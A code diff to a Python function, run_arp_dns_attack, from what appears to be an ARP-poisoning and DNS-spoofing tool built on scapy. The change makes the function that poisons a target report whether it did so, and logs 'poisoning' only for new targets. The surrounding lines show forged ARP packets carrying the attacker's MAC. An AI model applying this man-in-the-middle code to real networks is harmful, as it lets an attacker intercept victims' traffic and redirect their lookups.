@@ -187,10 +187,10 @@ def run_arp_dns_attack(
     skipped: list[str] = []
     domain = params.domain.rstrip(".").lower()
 
-    def activate(ip: str, mac: str) -> None:
+    def activate(ip: str, mac: str) -> bool:
         mac = mac.lower()
         if ip in target_macs:
-            return
+            return False
         target_macs[ip] = mac
         ever_poisoned.add(ip)
         # Send both an unsolicited reply and a forged request: some stacks
@@ -214,6 +214,7 @@ def run_arp_dns_attack(
                 hwsrc=attacker_mac,
             ),
         ]
+        return True
 
     for target_ip, target_mac in params.targets:
         expected_mac = target_mac.lower()
@@ -258,12 +259,12 @@ def run_arp_dns_attack(
                 # The pending device is awake and using its IP (e.g. it just
                 # rejoined Wi-Fi). Validate its MAC before poisoning it.
                 pending.pop(arp_src_ip, None)
-                activate(arp_src_ip, arp_src_mac)
-                print(
-                    f"[arp_dns] target now reachable: {arp_src_ip} ({arp_src_mac}); "
-                    "poisoning",
-                    flush=True,
-                )
+                if activate(arp_src_ip, arp_src_mac):
+                    print(
+                        f"[arp_dns] target now reachable: {arp_src_ip} "
+                        f"({arp_src_mac}); poisoning",
+                        flush=True,
+                    )
             if int(arp.op) == 1 and str(arp.pdst) == params.gateway_ip:
                 requester_ip = arp_src_ip
                 requester_mac = str(packet[scapy["Ether"]].src).lower()
@@ -393,12 +394,12 @@ def run_arp_dns_attack(
                         )
                         continue
                     pending.pop(target_ip, None)
-                    activate(target_ip, expected_mac)
-                    print(
-                        f"[arp_dns] target now reachable: {target_ip} ({expected_mac}); "
-                        "poisoning",
-                        flush=True,
-                    )
+                    if activate(target_ip, expected_mac):
+                        print(
+                            f"[arp_dns] target now reachable: {target_ip} "
+                            f"({expected_mac}); poisoning",
+                            flush=True,
+                        )
                 last_pending_check = now
             if now - last_mac_check >= params.mac_recheck_interval_s:
                 for target_ip, expected_mac in list(target_macs.items()):
